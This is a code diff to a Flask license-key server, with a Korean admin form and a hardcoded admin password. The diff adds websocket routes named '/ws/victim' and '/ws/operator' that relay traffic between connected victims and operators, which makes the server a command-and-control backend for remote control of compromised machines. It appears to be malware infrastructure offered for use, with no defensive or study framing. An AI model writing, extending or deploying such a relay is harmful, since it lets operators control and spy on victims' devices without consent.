@@ -1,11 +1,16 @@
 from flask import Flask, request, jsonify, render_template_string
+from flask_sock import Sock
 import sqlite3
 import os
 import secrets
 
 app = Flask(__name__)
+sock = Sock(app)
 DB_FILE = "licenses.db"
 ADMIN_PASS = "adadmin!"
+
+victims = {}
+operators = set()
 
 def init_db():
     conn = sqlite3.connect(DB_FILE)
@@ -101,6 +106,39 @@ def admin():
         <button type="submit">키 생성</button>
     </form>
     '''
+
+@sock.route('/ws/victim')
+def ws_victim(ws):
+    victim_id = id(ws)
+    print(f"[+] Victim connected: {victim_id}")
+    victims[victim_id] = ws
+    try:
+        while True:
+            data = ws.receive()
+            if data:
+                for op in list(operators):
+                    try: op.send(data)
+                    except: pass
+    except Exception as e:
+        pass
+    finally:
+        if victim_id in victims: del victims[victim_id]
+
+@sock.route('/ws/operator')
+def ws_operator(ws):
+    print("[+] Operator connected")
+    operators.add(ws)
+    try:
+        while True:
+            data = ws.receive()
+            if data:
+                for v in list(victims.values()):
+                    try: v.send(data)
+                    except: pass
+    except Exception as e:
+        pass
+    finally:
+        if ws in operators: operators.remove(ws)
 
 if __name__ == '__main__':
     app.run(host='0.0.0.0', port=5000)
